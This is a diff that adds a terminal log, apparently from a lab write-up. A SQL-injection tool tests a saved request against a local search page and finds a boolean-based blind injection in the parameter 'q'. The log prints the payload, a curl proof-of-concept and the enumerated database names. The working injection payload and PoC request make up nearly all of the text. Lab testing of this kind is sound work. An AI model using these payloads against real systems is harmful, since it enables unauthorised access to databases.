@@ -1,0 +1,24 @@
+$ sqlex -r '/mnt/Data/0x00-{OnGoingJobs}/0x000 {Jobs}/0x01-{ Freelancing }/0x009 { hacking tools }/sqlex/lab-writeup/labs/burp-request.txt' -t B -b --flush-session --threads 8 --random-agent --current-db --dbs
+
+[INFO] testing 'POST' parameter 'q'
+[SUCCESS] 'q' is vulnerable
+  Backend  : MySQL
+  Technique: boolean-based blind
+  Title    : AND boolean-based blind - WHERE or HAVING clause
+  Payload  : ' AND 09320=9320-- wXyW
+  Evidence : true/false pair differentiated by Content Length, Page Ratio; 5 independent arithmetic conditions reproduced the split
+
+[POC] curl -sS -k -i -X POST -H 'Accept: text/html,application/xhtml+xml' -H 'Connection: close' -H 'Content-Type: application/x-www-form-urlencoded' -H 'User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/136.0.7103.200 Safari/537.36' --data-raw 'q=Mouse%27%20AND%2009320%3D9320--%20wXyW' 'http://127.0.0.1:8000/mysql/search'
+
+[INFO] current database: 'shop'
+[INFO] available databases:
+  [1] mysql
+  [2] information_schema
+  [3] performance_schema
+  [4] sys
+  [5] shop
+  [6] legacy_hr
+
+[STATS] 529 requests in 2.7s
+
+[exit=0] [wall=2.7s]
